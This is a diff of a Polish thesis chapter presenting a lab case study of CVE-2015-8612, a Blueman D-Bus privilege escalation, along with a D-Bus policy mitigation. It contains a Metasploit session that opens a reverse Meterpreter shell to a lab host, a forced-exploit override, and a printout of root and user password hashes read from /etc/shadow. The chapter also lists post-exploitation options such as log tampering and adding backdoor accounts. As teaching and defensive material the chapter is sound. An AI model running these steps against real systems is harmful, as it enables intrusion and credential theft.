@@ -1,19 +1,9 @@
 \chapter{Studium przypadku 2: Eskalacja pionowa}\label{ch:cs2-pionowa}
 
 \section{Konfiguracja i architektura środowiska}\label{sec:cs2-srodowisko}
-Drugie studium przypadku analizuje podatność lokalnej eskalacji uprawnień (ang. \textit{Local Privilege Escalation} -- LPE) w usłudze zarządzania urządzeniami Bluetooth. Środowisko testowe zbudowano na maszynie wirtualnej w środowisku VirtualBox z zainstalowanym systemem Ubuntu 14.04.5 LTS (jądro \code{4.4.0-142-generic}, architektura \code{x86_64}). Na maszynie utrzymano dwa główne konta użytkowników: konto nieuprzywilejowanego użytkownika \code{user} oraz konto administracyjne \code{root}.
+Drugie studium przypadku analizuje podatność lokalnej eskalacji uprawnień (\textit{Local Privilege Escalation}, LPE) w usłudze zarządzania urządzeniami Bluetooth. Środowisko testowe obejmuje dwie maszyny wirtualne w VirtualBox, połączone izolowaną siecią \code{Host-Only} (\mbox{\code{192.168.100.0/24}}): maszynę atakującą Kali Linux (\code{192.168.100.1}) z frameworkiem Metasploit oraz maszynę docelową z systemem Ubuntu 14.04.5 LTS (\code{192.168.100.2}, jądro \code{4.4.0-142-generic}, architektura \code{x86_64}). Na maszynie docelowej utrzymano konto nieuprzywilejowanego użytkownika \code{user} (\mbox{\code{UID 1000}}) oraz konto administracyjne \code{root} (\mbox{\code{UID 0}}).
 
-W celu przeprowadzenia eksperymentu na systemie zainstalowano pakiet \code{blueman} w wersji \code{1.23}, zawierający podatny demon pomocniczy \code{blueman-mechanism}. Usługa ta uruchamiana jest automatycznie na magistrali systemowej D-Bus z uprawnieniami superużytkownika (\code{root}) w celu wykonywania operacji sieciowych i konfiguracyjnych.
-
-\lead{Rola oprogramowania Blueman i architektura podziału uprawnień}
-Oprogramowanie \code{blueman} to graficzny menedżer urządzeń Bluetooth dla systemów Linux, ułatwiający zarządzanie połączeniami bezprzewodowymi (parowanie urządzeń, transfer plików OBEX, obsługa interfejsów sieciowych PAN/DUN) bez konieczności obsługi narzędzi konsolowych. 
-
-Aplikacja opiera się na dwuwarstwowej architekturze:
-\begin{itemize}
-    \item \textbf{Interfejs użytkownika (GUI):} Działa w kontekście zwykłego konta (\code{user}, \code{UID 1000}) i odpowiada za prezentację opcji w środowisku graficznym.
-    \item \textbf{Demon wykonawczy (\code{blueman-mechanism}):} Ponieważ operacje sieciowe (np. podnoszenie interfejsów, konfiguracja klientów DHCP) wymagają praw administracyjnych, aplikacja deleguje je do osobnego demona działającego w tle z uprawnieniami \code{root} (\code{UID 0}). Komunikacja pomiędzy interfejsem graficznym a demonem odbywa się za pośrednictwem systemowej magistrali komunikatów D-Bus (\code{org.blueman.Mechanism}).
-\end{itemize}
-Brak właściwej weryfikacji i sanityzacji parametrów wejściowych przesyłanych tą magistralą do demona działającego z prawami superużytkownika stanowi bezpośrednią przyczynę analizowanej podatności.
+Na systemie docelowym zainstalowano pakiet \code{blueman} (\code{1.23-git201403102151-1ubuntu1}), zawierający demon pomocniczy \code{blueman-mechanism}. Usługa ta aktywuje się automatycznie na żądanie na magistrali systemowej D-Bus z uprawnieniami superużytkownika (\code{root}) w celu wykonywania operacji sieciowych i konfiguracyjnych dla menedżera Bluetooth Blueman. Parametry środowiska testowego zestawiono w Tabeli \ref{tab:cs2-srodowisko}.
 
 \vspace{-0.5em}
 \begin{table}[H]
@@ -25,20 +15,22 @@ Brak właściwej weryfikacji i sanityzacji parametrów wejściowych przesyłanyc
     \toprule
     \hcell{Komponent} & \hcell{Konfiguracja i obserwowane parametry} \\
     \midrule
-    System gospodarza & Ubuntu 14.04.5 LTS, jądro \code{4.4.0-142-generic} (\code{x86\_64}), VirtualBox \\
-    Podatna usługa & \code{blueman 1.23-git201403102151} (\code{blueman-mechanism} z \code{EUID=0}) \\
-    Magistrala IPC & System D-Bus (\code{dbus-daemon}), usługa \code{org.blueman.Mechanism} \\
+    Maszyna docelowa (cel) & Ubuntu 14.04.5 LTS, jądro \code{4.4.0-142-generic} (\code{x86\_64}), VirtualBox, \code{192.168.100.2} \\
+    Maszyna atakująca & Kali Linux (\code{192.168.100.1}), Metasploit Framework \\
+    Sieć laboratoryjna & VirtualBox \code{Host-Only}, \mbox{\code{192.168.100.0/24}} \\
+    Podatna usługa & \code{blueman 1.23-git201403102151} (\code{blueman-mechanism} z \mbox{\code{EUID = 0}}) \\
+    Magistrala IPC & Magistrala systemowa D-Bus (\code{dbus-daemon}), usługa \code{org.blueman.Mechanism} \\
     Konta użytkowników & \code{user} (\code{UID 1000}, brak praw w \code{sudoers}) oraz \code{root} (\code{UID 0}) \\
-    Baza haseł \code{/etc/shadow} & Prawa \code{0640 root:shadow} \\
+    Baza haseł \code{/etc/shadow} & Prawa \mbox{\code{0640 root:shadow}} \\
     \bottomrule
   \end{tabularx}
 \end{table}
 \vspace{-0.5em}
 
-Przed przystąpieniem do przeprowadzenia ataku zweryfikowano stan środowiska testowego, w tym obecność zainstalowanego podatnego pakietu \code{blueman}, nieuprzywilejowany poziom przywilejów konta \code{user} oraz brak bezpośredniego dostępu do pliku \code{/etc/shadow}. Wyniki weryfikacji bazowej przedstawiono w Listingu \ref{lst:cs2-host-baseline}.
+Przed przystąpieniem do ataku zweryfikowano stan środowiska testowego, potwierdzając obecność podatnej wersji pakietu \code{blueman}, nieuprzywilejowany kontekst konta \code{user}, aktywność usługi \code{org.blueman.Mechanism} na magistrali systemowej D-Bus oraz brak bezpośredniego dostępu do pliku \code{/etc/shadow}. Wyniki weryfikacji bazowej przedstawiono w Listingu \ref{lst:cs2-host-baseline}.
 
 \noindent\begin{minipage}{\linewidth}
-\begin{lstlisting}[style=terminal, caption={Weryfikacja parametrów bazowych środowiska i uprawnień użytkownika \texttt{user}}, label={lst:cs2-host-baseline}]
+\begin{lstlisting}[style=terminal, basicstyle=\ttfamily\scriptsize\linespread{0.95}\selectfont, aboveskip=0.5em, belowskip=0.5em, caption={Weryfikacja parametrów bazowych środowiska i uprawnień użytkownika \texttt{user}}, label={lst:cs2-host-baseline}]
 user@user-VirtualBox:~$ uname -a
 Linux user-VirtualBox 4.4.0-142-generic #168~14.04.1-Ubuntu SMP Sat Jan 19 11:26:28 UTC 2019 x86_64 x86_64 x86_64 GNU/Linux
 user@user-VirtualBox:~$ id
@@ -46,59 +38,51 @@ uid=1000(user) gid=1000(user) groups=1000(user),4(adm),24(cdrom),30(dip),46(plug
 user@user-VirtualBox:~$ cat /etc/shadow
 cat: /etc/shadow: Permission denied
 user@user-VirtualBox:~$ dpkg -l | grep blueman
-ii  blueman                                               1.23-git201403102151-1ubuntu1                        amd64        Graphical bluetooth manager
-user@user-VirtualBox:~$ dbus-send --system --print-reply \
-  --dest=org.blueman.Mechanism \
-  /org/blueman/mechanism \
-  org.freedesktop.DBus.Peer.Ping
+ii  blueman  1.23-git201403102151-1ubuntu1  amd64  Graphical bluetooth manager
+user@user-VirtualBox:~$ dbus-send --system --print-reply --dest=org.blueman.Mechanism /org/blueman/mechanism org.freedesktop.DBus.Peer.Ping
 method return sender=:1.56 -> dest=:1.55 reply_serial=2
 \end{lstlisting}
 \end{minipage}
 
 \section{Charakterystyka wektora i analiza podatności}\label{sec:cs2-teoria-podatnosc}
 
-Podatność CVE-2015-8612 klasyfikowana jest w klasyfikacji CWE jako \code{CWE-94} (\textit{Improper Control of Generation of Code / Code Injection}) oraz \code{CWE-20} (\textit{Improper Input Validation}). W klasyfikacji MITRE ATT\&CK odpowiada technice \code{T1068} (\textit{Exploitation for Privilege Escalation}).
+Podatność \code{CVE-2015-8612} \cite{mitre-cve-2015-8612} klasyfikowana jest jako \code{CWE-94} (\textit{Improper Control of Generation of Code}) \cite{mitre-cwe-94} oraz \code{CWE-20} (\textit{Improper Input Validation}) \cite{mitre-cwe-20}. W \textit{MITRE ATT\&CK} odpowiada technice \code{T1068} (\textit{Exploitation for Privilege Escalation}) \cite{mitre-attack-t1068}. Błąd odkrył i opisał w 2015 roku Sebastian Krahmer w wersjach pakietu \code{blueman} starszych niż \mbox{\code{2.0.3}} \cite{blueman-fix-203}.
 
-\lead{Architektura interfejsu D-Bus i przyczyna źródłowa}
-Aplikację \code{blueman} można przedstawić za pomocą modelu dwuwarstwowego składającego się z dwóch komponentów o odmiennych poziomach przywilejów:
+\lead{Architektura podziału uprawnień i interfejs D-Bus}
+Aplikacja Blueman rozdziela interfejs użytkownika od uprzywilejowanych operacji sieciowych za pomocą trzech współpracujących elementów:
 \begin{itemize}
-    \item \textbf{Interfejs użytkownika (GUI):} Odpowiada za okno aplikacji i reakcję na akcje użytkownika. Działa z uprawnieniami zwykłego konta (\code{UID 1000}), w związku z czym nie posiada prawa do bezpośredniego wprowadzania zmian w konfiguracji sieciowej systemu.
-    \item \textbf{Demon wykonawczy (\code{blueman-mechanism}):} Działa w tle jako usługa systemowa z uprawnieniami superużytkownika (\code{root}, \code{UID 0}). Posiada pełne przywileje do modyfikacji interfejsów oraz uruchamiania procesów systemowych.
-    \item \textbf{Magistrala D-Bus (\code{org.blueman.Mechanism}):} Pełni rolę kanału IPC (ang. \textit{Inter-Process Communication}). Interfejs graficzny przesyła nią żądania wykonania operacji, które są odbierane i przetwarzane przez demona.
+    \item \textbf{Interfejs użytkownika (GUI):} działa w kontekście zwykłego konta (\code{user}, \mbox{\code{UID 1000}}) i odpowiada za obsługę opcji w środowisku graficznym, nie posiadając uprawnień do bezpośredniej konfiguracji sieci.
+    \item \textbf{Magistrala D-Bus (usługa \code{org.blueman.Mechanism}):} pełni rolę kanału komunikacji międzyprocesowej (IPC), którym interfejs przesyła żądania operacji sieciowych do usługi systemowej \cite{dbus-spec}.
+    \item \textbf{Demon wykonawczy (\code{blueman-mechanism}):} działa w tle jako usługa systemowa z uprawnieniami superużytkownika (\code{root}, \mbox{\code{UID 0}}) i posiada pełne przywileje do modyfikacji interfejsów sieciowych oraz uruchamiania usług DHCP.
 \end{itemize}
 
-\lead{Przebieg wywołania funkcji \texttt{EnableNetwork}}
-Podczas aktywacji udostępniania sieci przez Bluetooth, interfejs graficzny przesyła do demona komunikat D-Bus wywołujący metodę \code{EnableNetwork} wraz z parametrem \code{dhcp_handler}. Zadaniem tego parametru jest wskazanie nazwy programu odpowiedzialnego za przydzielanie adresów IP (np. \code{dnsmasq} lub \code{dhcpcd}).
-
-\lead{Analiza przyczyny źródłowej wtyczki \texttt{Network.py}}
-Podatność wynika z braku właściwej walidacji danych wejściowych w metodzie \code{set_dhcp_handler} wtyczki \code{Network.py}. Odbierając żądanie D-Bus, demon \code{blueman-mechanism} przekazuje zawartość parametru \code{dhcp_handler} bezpośrednio do wbudowanej w język Python funkcji \code{eval()}:
+\lead{Mechanizm wywołania \texttt{EnableNetwork} i błąd w \texttt{Network.py}}
+Podczas aktywacji udostępniania sieci przez Bluetooth interfejs przesyła do demona komunikat D-Bus wywołujący metodę \code{EnableNetwork} z parametrem \code{dhcp_handler}, wskazującym nazwę klasy obsługującej serwer DHCP (np. \code{DnsMasqHandler} lub \code{DhcpdHandler}). Przyczyna źródłowa podatności \code{CVE-2015-8612} leży w metodzie \code{EnableNetwork} wtyczki \code{blueman/plugins/mechanism/Network.py} (wywołującej \code{nc.set_dhcp_handler()} przez \code{eval()}), połączonej z brakiem egzekwowania autoryzacji Polkit dla tej ścieżki \cite{blueman-fix-203}:
 \begin{itemize}
-    \item \textbf{Wzorzec bezpieczny (Biała lista):} Prawidłowo zaimplementowany mechanizm powinien ograniczać dopuszczalne wartości parametru do statycznej listy zdefiniowanych aplikacji (ang. \textit{whitelist}, np. \code{dhcpcd}, \code{dnsmasq}) i uruchamiać je poprzez bezpieczny interfejs jądra/usługi (np. \code{subprocess.Popen}).
-    \item \textbf{Podatna implementacja (\code{eval}):} Użycie funkcji \code{eval()} powoduje bezrefleksyjną interpretację przekazanego ciągu znaków jako dynamicznego kodu Python. Zamiast statycznej nazwy pliku wykonywalnego, interpretator wykonuje dowolne wyrażenie językowe w kontekście procesowym superużytkownika (\code{EUID = 0}).
+    \item \textbf{Podatna implementacja (\code{eval}):} demon \code{blueman-mechanism} przekazywał ciąg \code{dhcp_handler} bezpośrednio do wyrażenia \code{eval("nc.set_dhcp_handler(%s)" % dhcp_handler)} bez weryfikacji typu ani dopuszczalnych wartości. Zamiast nazwy predefiniowanej klasy interpretator Pythona wykonywał dowolny kod w kontekście \code{EUID = 0}.
+    \item \textbf{Wzorzec bezpieczny (słownik klas i Polkit):} w poprawionej wersji \mbox{\code{2.0.3}} wywołanie \code{eval()} zastąpiono statycznym mapowaniem dopuszczalnych nazw handlerów przez słownik klas (\textit{allowlist}) oraz wymuszono weryfikację uprawnień wywołującego przez Polkit (\code{confirm_authorization} dla akcji \code{org.blueman.network.setup}) \cite{blueman-fix-203}.
 \end{itemize}
 
-\lead{Wpływ na bezpieczeństwo (Eskalacja uprawnień)}
-Dowolny nieuprzywilejowany użytkownik zalogowany w systemie może wygenerować i wysłać własny komunikat D-Bus do usługi \code{org.blueman.Mechanism}. Zamiast prawidłowej nazwy programu sieciowego, atakujący umieszcza w parametrze \code{dhcp_handler} złośliwy ładunek w języku Python. Demon \code{blueman-mechanism} przekazuje ten kod bezpośrednio do funkcji \code{eval()}, co powoduje wykonanie polecenia w kontekście konta \code{root} i natychmiastowe przejęcie pełnej kontroli nad systemem.
+\lead{Warunek nadużycia i wpływ na ochronę bazy haseł}
+Ponieważ domyślna konfiguracja magistrali D-Bus dopuszcza wysyłanie żądań do usługi \code{org.blueman.Mechanism} przez zwykłych użytkowników, a demon aktywuje się automatycznie przy pierwszym zapytaniu, atakujący nie potrzebuje fizycznego adaptera Bluetooth ani aktywnych połączeń bezprzewodowych. Wystarczy lokalna nieuprzywilejowana powłoka, aby przesłać złośliwe wyrażenie Pythona w argumencie \code{dhcp_handler} i przejąć kontekst \code{UID 0}, co znosi bariery DAC chroniące \code{/etc/shadow}. Przepływ żądania w stanie podatnym oraz jego zablokowanie polityką D-Bus przedstawiono na Rysunku \ref{fig:cs2-dbus-flow}.
 
-Ponieważ demon aktywuje się na magistrali D-Bus automatycznie przy pierwszym zapytaniu, atakujący nie potrzebuje podłączonego fizycznego modułu Bluetooth ani aktywnych połączeń bezprzewodowych. Wystarczy lokalny dostęp do nieuprzywilejowanej powłoki systemowej.
+\TikzFigure[0.95]{cs2/blueman_dbus_flow.tex}{Przepływ wywołania \texttt{EnableNetwork} przez magistralę D-Bus w stanie podatnym oraz blokada polityką \texttt{deny}.}{fig:cs2-dbus-flow}
 
 \section{Przebieg eksploatacji i eskalacja uprawnień}\label{sec:cs2-eksploatacja}
-Eskalację uprawnień przeprowadzono z wykorzystaniem frameworka Metasploit i dedykowanego modułu \code{exploit/linux/local/blueman_set_dhcp_handler_dbus_priv_esc}.
+Eskalację uprawnień przeprowadzono z maszyny atakującej Kali Linux za pomocą frameworka Metasploit i dedykowanego modułu \code{exploit/linux/local/blueman_set_dhcp_handler_dbus_priv_esc}.
 
 \lead{Kroki eksploatacji}
 \begin{enumerate}
-    \item \textbf{Pozyskanie sesji wstępnej:} Uzyskanie nieuprzywilejowanej sesji (\code{Meterpreter} / \code{Shell}) w kontekście konta \code{user} (zidentyfikowanej jako \code{SESSION 1}).
-    \item \textbf{Wybór modułu w Metasploit:} Wybór modułu lokalnej eskalacji uprawnień w \code{msfconsole} (\code{exploit/linux/local/blueman_set_dhcp_handler_dbus_priv_esc}).
-    \item \textbf{Konfiguracja parametrów:} Skonfigurowanie identyfikatora sesji nadrzędnej oraz ładunku zwrotnego (np. \code{linux/x64/meterpreter/reverse_tcp}).
-    \item \textbf{Wykonanie modułu:} Metasploit nawiązuje połączenie z usługą D-Bus \code{org.blueman.Mechanism} i przesyła złośliwy ciąg znaków w parametrze \code{dhcp_handler}.
+    \item \textbf{Pozyskanie sesji wstępnej:} uzyskanie nieuprzywilejowanej sesji w kontekście konta \code{user} na maszynie docelowej (oznaczonej jako \code{SESSION 1}).
+    \item \textbf{Wybór modułu w Metasploit:} załadowanie modułu eskalacji lokalnej dla usługi Blueman w \code{msfconsole}.
+    \item \textbf{Konfiguracja parametrów:} wskazanie identyfikatora sesji bazowej (\code{SESSION 1}), ładunku zwrotnego (\code{linux/x64/meterpreter/reverse_tcp}) oraz adresu zwrotnego \code{LHOST} (\code{192.168.100.1}).
+    \item \textbf{Wykonanie modułu:} przesłanie ładunku poprzez interfejs D-Bus \code{org.blueman.Mechanism} w argumencie \code{dhcp_handler}.
 \end{enumerate}
 
-Zapis przebiegu udanej eksploatacji w konsoli Metasploit przedstawiono w Listingu \ref{lst:cs2-exploit-run}.
-
-
+Automatyczna procedura sprawdzająca modułu zwróciła komunikat o nierozpoznanej architekturze sesji (\code{Unknown session arch}) i oznaczyła cel jako niepodatny mimo zainstalowanej podatnej wersji pakietu \code{1.23-git201403102151-1ubuntu1}. W celu obejścia fałszywie negatywnego testu wstępnego wymuszono uruchomienie modułu opcją \mbox{\code{set ForceExploit true}}. Zapis przebiegu eksploatacji przedstawiono w Listingu \ref{lst:cs2-exploit-run}.
 
 \noindent\begin{minipage}{\linewidth}
-\begin{lstlisting}[style=terminal, caption={Przebieg wykonania modułu eskalacji uprawnień w Metasploit}, label={lst:cs2-exploit-run}]
+\begin{lstlisting}[style=terminal, basicstyle=\ttfamily\scriptsize\linespread{0.95}\selectfont, aboveskip=0.5em, belowskip=0.5em, caption={Przebieg wykonania modułu eskalacji uprawnień w Metasploit}, label={lst:cs2-exploit-run}]
 msf exploit(linux/local/blueman_set_dhcp_handler_dbus_priv_esc) > set SESSION 1
 SESSION => 1
 msf exploit(linux/local/blueman_set_dhcp_handler_dbus_priv_esc) > set PAYLOAD linux/x64/meterpreter/reverse_tcp
@@ -108,7 +92,7 @@ lhost => 192.168.100.1
 msf exploit(linux/local/blueman_set_dhcp_handler_dbus_priv_esc) > set ForceExploit true
 ForceExploit => true
 msf exploit(linux/local/blueman_set_dhcp_handler_dbus_priv_esc) > run
-[*] Started reverse TCP handler on 192.168.100.1:4444 
+[*] Started reverse TCP handler on 192.168.100.1:4444
 [!] SESSION may not be compatible with this module:
 [!]  * Unknown session arch
 [*] Running automatic check ("set AutoCheck false" to disable)
@@ -121,19 +105,17 @@ msf exploit(linux/local/blueman_set_dhcp_handler_dbus_priv_esc) > run
 
 meterpreter > getuid
 Server username: root
-
 \end{lstlisting}
 \end{minipage}
 
-
 \section{Analiza poeksploatacyjna}\label{sec:cs2-analiza-poeksploatacyjna}
-Po otwarciu nowej sesji Meterpreter (\code{session 2}), w której polecenie \code{getuid} zwróciło już konto \code{root} (Listing \ref{lst:cs2-exploit-run}), przełączono się na interaktywną powłokę systemową. Celem tego etapu było jednoznaczne potwierdzenie pełnych uprawnień w systemie, sprawdzenie dostępu do chronionych zasobów oraz ocena praktycznych skutków wykorzystania podatności CVE-2015-8612.
+Po otwarciu sesji Meterpreter z tożsamością \code{root} (Listing \ref{lst:cs2-exploit-run}) uruchomiono interaktywną powłokę systemową, aby zweryfikować identyfikatory procesu oraz dostęp do pliku \code{/etc/shadow}.
 
-\lead{Weryfikacja uprawnień i dostępu do pliku \code{/etc/shadow}}
+\lead{Weryfikacja uprawnień i dostępu do pliku \texttt{/etc/shadow}}
 W uruchomionej powłoce wykonano polecenia \code{whoami} oraz \code{id}, a następnie odczytano wpisy dotyczące kont \code{root} i \code{user} z pliku \code{/etc/shadow}. Zapis przeprowadzonej weryfikacji przedstawiono w Listingu \ref{lst:cs2-post-exploit}.
 
 \noindent\begin{minipage}{\linewidth}
-\begin{lstlisting}[style=terminal, caption={Weryfikacja tożsamości procesowej oraz uzyskanie dostępu do pliku \texttt{/etc/shadow} po udanej eskalacji}, label={lst:cs2-post-exploit}]
+\begin{lstlisting}[style=terminal, basicstyle=\ttfamily\scriptsize\linespread{0.95}\selectfont, aboveskip=0.5em, belowskip=0.5em, caption={Weryfikacja tożsamości procesowej oraz uzyskanie dostępu do pliku \texttt{/etc/shadow} po udanej eskalacji}, label={lst:cs2-post-exploit}]
 meterpreter > shell
 Process 1668 created.
 Channel 1 created.
@@ -144,43 +126,40 @@ uid=0(root) gid=0(root) groups=0(root)
 grep -E 'root|user' /etc/shadow
 root:$6$ExXRJdDXMbEJ6yS8$HOa1QEeOCXj0mly20zvQsGfLRBPidrExAFzNHwr/Fy/h8aI3j7sZkywoibvunS9z8ALOicbgYuRx4kLM015Pc.:20779:0:99999:7:::
 user:$6$vpTeQXb85zSNvZYH$yJpwHwyw9BfoIY9.hoA5qcdo/YdbR5DJX1TM02Nx3enULECLDJXZRJQuAssyQ3u3svqoy81fqH9g/1wZgypL91:20779:0:99999:7:::
-
-
 \end{lstlisting}
 \end{minipage}
 
 \lead{Porównanie ze stanem bazowym}
 Zestawienie powyższych wyników ze stanem sprzed ataku (Listing \ref{lst:cs2-host-baseline}) potwierdza udaną eskalację pionową:
 \begin{itemize}
-    \item \textbf{Zmiana kontekstu użytkownika:} Konto zmieniło się z nieuprzywilejowanego \code{user} (\code{UID 1000}) na superużytkownika \code{root} (\code{UID 0}).
-    \item \textbf{Dostęp do chronionych plików:} Wcześniej próba odczytu pliku \code{/etc/shadow} kończyła się błędem \code{Permission denied}. Po eskalacji system pozwolił na pełny odczyt skrótów haseł SHA-512 (\code{\$6\$}).
-    \item \textbf{Ślady na dysku:} Jak widać w Listingu \ref{lst:cs2-exploit-run}, moduł Metasploit zapisał tymczasowy ładunek w katalogu \code{/tmp} (\code{/tmp/.LMaxuMcldZ}), a po zestawieniu sesji automatycznie go usunął, ograniczając pozostawione artefakty.
+    \item \textbf{Zmiana kontekstu użytkownika:} tożsamość procesu zmieniła się z nieuprzywilejowanego konta \code{user} (\mbox{\code{UID 1000}}) na superużytkownika \code{root} (\mbox{\code{UID 0}}).
+    \item \textbf{Dostęp do chronionych plików:} przed eskalacją odczyt pliku \code{/etc/shadow} kończył się błędem \code{Permission denied}; po uzyskaniu \code{UID 0} proces odczytał pełne rekordy kont \code{root} i \code{user} ze skrótami w formacie \code{SHA-512-crypt} (\code{$6$}) \cite{libxcrypt-crypt}.
+    \item \textbf{Ślady na dysku:} jak widać w Listingu \ref{lst:cs2-exploit-run}, moduł Metasploit zapisał tymczasowy ładunek w katalogu \code{/tmp} (\code{/tmp/.LMaxuMcldZ}), a po zestawieniu sesji automatycznie go usunął.
 \end{itemize}
 
-\lead{Wpływ na bezpieczeństwo (Triada CIA)}
-Uzyskanie powłoki z uprawnieniami \code{root} bezpośrednio na hoście (bez izolacji kontenerowej oraz bez ograniczających profili AppArmor/SELinux dla usługi \code{blueman-mechanism}) oznacza pełne przejęcie maszyny i naruszenie wszystkich filarów triady CIA:
+\lead{Konsekwencje dla bazy haseł i systemu docelowego}
+Uzyskanie powłoki \code{root} bezpośrednio na maszynie docelowej (bez izolacji kontenerowej oraz bez profilu AppArmor lub SELinux ograniczającego demona \code{blueman-mechanism}) skutkuje pełnym przejęciem systemu:
 \begin{itemize}
-    \item \textbf{Poufność (Confidentiality):} Atakujący może odczytać dowolne dane na dysku, w tym skróty haseł z \code{/etc/shadow} (które można następnie próbować łamać offline), klucze prywatne SSH oraz pliki wszystkich użytkowników.
-    \item \textbf{Integralność (Integrity):} Możliwa jest dowolna modyfikacja plików systemowych, utworzenie dodatkowego konta z uprawnieniami administratora, instalacja trwałego dostępu (\textit{backdoor}) oraz czyszczenie logów (np. \code{/var/log/auth.log}).
-    \item \textbf{Dostępność (Availability):} Pełne uprawnienia pozwalają na zatrzymanie usług systemowych, zmianę konfiguracji sieci lub usunięcie danych z dysku, co prowadzi do całkowitego unieruchomienia systemu.
+    \item \textbf{Poufność bazy haseł:} odczyt skrótów \code{SHA-512-crypt} (\code{$6$}) z \code{/etc/shadow} przenosi łamanie haseł w tryb offline poza limity PAM opisane w Sekcji \ref{sec:ochrona-bazy-hasel}; ze względu na brak trudności pamięciowej tego algorytmu ataki słownikowe na GPU są wielokrotnie szybsze niż dla funkcji \code{yescrypt}.
+    \item \textbf{Integralność bazy kont i systemu:} kontekst \code{UID 0} pozwala bezpośrednio podmienić skrót hasła w \code{/etc/shadow}, dopisać konto administracyjne w \code{/etc/passwd}, umieścić klucze dostępu w \code{/root/.ssh} oraz zmodyfikować dzienniki logowania (np. \code{/var/log/auth.log}).
+    \item \textbf{Dostępność usług:} pełne uprawnienia administracyjne pozwalają zatrzymywać usługi systemowe, zmieniać konfigurację sieci lub usuwać dane na maszynie docelowej.
 \end{itemize}
 
 \section{Mitygacja podatności i weryfikacja zabezpieczeń}\label{sec:cs2-mitygacja}
-Skuteczne usunięcie ryzyka związanego z podatnością CVE-2015-8612 wymaga wyeliminowania możliwości wywoływania niezwalidowanego kodu przez nieuprzywilejowanych użytkowników za pośrednictwem usługi \code{org.blueman.Mechanism}. W praktyce można to osiągnąć poprzez aktualizację oprogramowania, ograniczenie uprawnień na poziomie mechanizmu Polkit lub wyłączenie zbędnej usługi.
+Zgodnie z modelem obrony przestrzeni użytkownika (Sekcja \ref{sec:mechanizmy-obronne}), usunięcie ryzyka związanego z \code{CVE-2015-8612} wymaga wyeliminowania możliwości wykonywania niezweryfikowanego kodu za pośrednictwem usługi \code{org.blueman.Mechanism}.
 
 \lead{Zalecane działania mitygacyjne}
 \begin{itemize}
-    \item \textbf{Aktualizacja pakietu \code{blueman}:} Podstawowym i docelowym rozwiązaniem jest aktualizacja oprogramowania \code{blueman} do wersji \code{2.0.3} lub nowszej. W poprawionej wersji usunięto niebezpieczne wywołanie funkcji \code{eval()} w pliku \code{Network.py} i zastąpiono je bezpiecznym wyborem obsługiwanych narzędzi DHCP.
-    \item \textbf{Ograniczenie uprawnień przez Polkit:} Jeśli natychmiastowa aktualizacja pakietu nie jest możliwa, należy wymusić uwierzytelnianie administratora dla akcji D-Bus związanych z usługą Blueman, w szczególności dla \code{org.blueman.network.setup}.
-    \item \textbf{Redukcja powierzchni ataku:} Na maszynach, które nie korzystają z urządzeń Bluetooth (np. serwerach lub środowiskach zwirtualizowanych), najlepszą praktyką jest całkowite odinstalowanie pakietu \code{blueman} lub zablokowanie dostępu do usługi \code{org.blueman.Mechanism} w konfiguracji magistrali D-Bus (\code{/etc/dbus-1/system.d/org.blueman.Mechanism.conf}).
+    \item \textbf{Aktualizacja pakietu \code{blueman}:} docelowym rozwiązaniem jest aktualizacja do wersji \mbox{\code{2.0.3}} lub nowszej, w której usunięto wywołanie \code{eval()} w pliku \code{Network.py}, zastępując je słownikiem obsługiwanych klas DHCP i weryfikacją uprawnień Polkit \cite{blueman-fix-203}.
+    \item \textbf{Ograniczenie uprawnień przez Polkit:} jeśli natychmiastowa aktualizacja nie jest możliwa, należy wymusić uwierzytelnianie administratora dla akcji D-Bus usługi Blueman, w szczególności dla \code{org.blueman.network.setup}.
+    \item \textbf{Redukcja powierzchni ataku:} na maszynach niekorzystających z urządzeń Bluetooth (np. serwerach lub środowiskach zwirtualizowanych) należy odinstalować pakiet \code{blueman} albo zablokować dostęp do usługi \code{org.blueman.Mechanism} w konfiguracji magistrali D-Bus \cite{dbus-spec}.
 \end{itemize}
 
 \lead{Wdrożenie polityki D-Bus}
-Jako weryfikowalny środek zaradczy w środowisku testowym zmodyfikowano plik polityki magistrali systemowej D-Bus \code{/etc/dbus-1/system.d/org.blueman.Mechanism.conf}. W sekcji domyślnej (\code{context="default"}) dodano regułę \code{deny} dla parametru \code{send\_destination="org.blueman.Mechanism"}, dzięki czemu demon D-Bus odrzuca komunikaty wysyłane przez zwykłych użytkowników jeszcze przed ich przekazaniem do podatnego kodu w usłudze Blueman. Zmodyfikowaną konfigurację przedstawiono w Listingu \ref{lst:cs2-dbus-policy}.
+Jako weryfikowalny środek zaradczy w środowisku testowym zmodyfikowano plik polityki magistrali systemowej D-Bus \code{/etc/dbus-1/system.d/org.blueman.Mechanism.conf}. W sekcji domyślnej (\code{context="default"}) dodano regułę \code{deny} z atrybutem \code{send_destination="org.blueman.Mechanism"}, dzięki czemu \code{dbus-daemon} odrzuca komunikaty wysyłane przez zwykłych użytkowników przed przekazaniem ich do demona Blueman. Zawartość wdrożonego pliku konfiguracyjnego przedstawiono w Listingu \ref{lst:cs2-dbus-policy}.
 
 \noindent\begin{minipage}{\linewidth}
-\begin{lstlisting}[style=terminal, caption={Konfiguracja polityki D-Bus blokująca dostęp nieuprzywilejowanych użytkowników do usługi \texttt{org.blueman.Mechanism}}, label={lst:cs2-dbus-policy}]
-root@user-VirtualBox:~# cat org.blueman.Mechanism.conf
+\begin{lstlisting}[style=code, language=XML, basicstyle=\ttfamily\scriptsize\linespread{0.92}\selectfont, aboveskip=0.3em, belowskip=0.3em, caption={Konfiguracja polityki D-Bus (\texttt{org.blueman.Mechanism.conf}) blokująca dostęp zwykłych użytkowników}, label={lst:cs2-dbus-policy}]
 <?xml version="1.0" encoding="UTF-8"?> <!-- -*- XML -*- -->
 
 <!DOCTYPE busconfig PUBLIC
@@ -198,10 +177,10 @@ root@user-VirtualBox:~# cat org.blueman.Mechanism.conf
 \end{minipage}
 
 \lead{Weryfikacja skuteczności zabezpieczenia}
-Po wdrożeniu polityki D-Bus i przeładowaniu konfiguracji ponownie uruchomiono ten sam moduł Metasploit z poziomu nieuprzywilejowanego konta \code{user} (\code{SESSION 1}). Jak przedstawiono w Listingu \ref{lst:cs2-mitigation-verify}, już na etapie automatycznego sprawdzenia moduł zgłosił brak dostępu do interfejsu \code{org.blueman.Mechanism.EnableNetwork}, a nawet przy wymuszeniu uruchomienia (\code{ForceExploit true}) próba wykonania ładunku zakończyła się niepowodzeniem i nie utworzono nowej sesji Meterpreter. Potwierdza to skuteczne zablokowanie wektora lokalnej eskalacji uprawnień.
